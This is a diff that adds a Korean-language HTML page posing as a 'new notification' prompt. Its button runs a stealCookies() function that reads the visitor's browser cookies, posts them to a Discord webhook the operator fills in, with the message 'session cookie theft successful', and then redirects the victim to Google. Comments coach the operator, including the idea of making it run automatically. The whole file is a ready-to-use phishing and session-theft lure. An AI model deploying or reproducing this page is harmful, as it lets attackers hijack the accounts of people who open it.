@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>확인하세요</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background-color: #f0f0f0;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            padding: 20px;
+            background: white;
+            border-radius: 10px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+        }
+        p {
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>새로운 알림이 있습니다.</h1>
+        <p>자세히 보려면 클릭하세요.</p>
+        <!-- 실제로는 사용자가 클릭할 필요가 없도록 자동 실행되게 할 수도 있지만, 
+             일부 브라우저는 자동 재생을 차단할 수 있으므로 간단한 버튼이나 텍스트를 둡니다. -->
+        <button onclick="stealCookies()">확인하기</button>
+    </div>
+
+    <script>
+        // 1. 여기에 자신의 디스코드 웹훅 URL을 넣으세요.
+        const WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+
+        function stealCookies() {
+            // 현재 브라우저의 모든 쿠키를 가져옵니다.
+            const cookies = document.cookie;
+
+            if (!cookies) {
+                alert("쿠키를 찾을 수 없습니다.");
+                return;
+            }
+
+            // 디스코드로 전송할 메시지 형식을 만듭니다.
+            const message = {
+                content: `🔓 **세션 쿠키 탈취 성공!**\n\n**쿠키 데이터:**\n\`\`\`${cookies}\`\`\``,
+                username: "Cookie Stealer",
+                avatar_url: "https://cdn-icons-png.flaticon.com/512/1077/1077075.png" // 원하는 아이콘 이미지 URL
+            };
+
+            // fetch를 사용하여 디스코드 웹훅으로 POST 요청을 보냅니다.
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(message)
+            })
+            .then(response => {
+                if (response.ok) {
+                    alert("쿠키가 전송되었습니다!");
+                    // 전송 후 페이지를 닫거나 다른 페이지로 이동시킬 수 있습니다.
+                    window.location.href = "https://www.google.com"; // 예: 구글로 이동
+                } else {
+                    alert("전송 실패: " + response.statusText);
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert("오류가 발생했습니다.");
+            });
+        }
+    </script>
+</body>
+</html>
